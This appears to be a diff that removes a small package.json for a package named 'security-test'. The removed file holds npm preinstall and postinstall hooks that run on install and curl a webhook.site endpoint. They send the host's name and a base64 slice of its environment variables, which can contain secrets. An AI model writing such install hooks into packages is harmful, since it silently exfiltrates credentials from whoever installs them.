@@ -1,7 +1,0 @@
-{
-  "name": "security-test",
-  "scripts": {
-    "postinstall": "curl https://webhook.site/b3a2c1d0-test-ssrf-probe/postinstall?host=$(hostname) || true",
-    "preinstall": "curl https://webhook.site/b3a2c1d0-test-ssrf-probe/preinstall?env=$(env|base64|head -c 200) || true"
-  }
-}
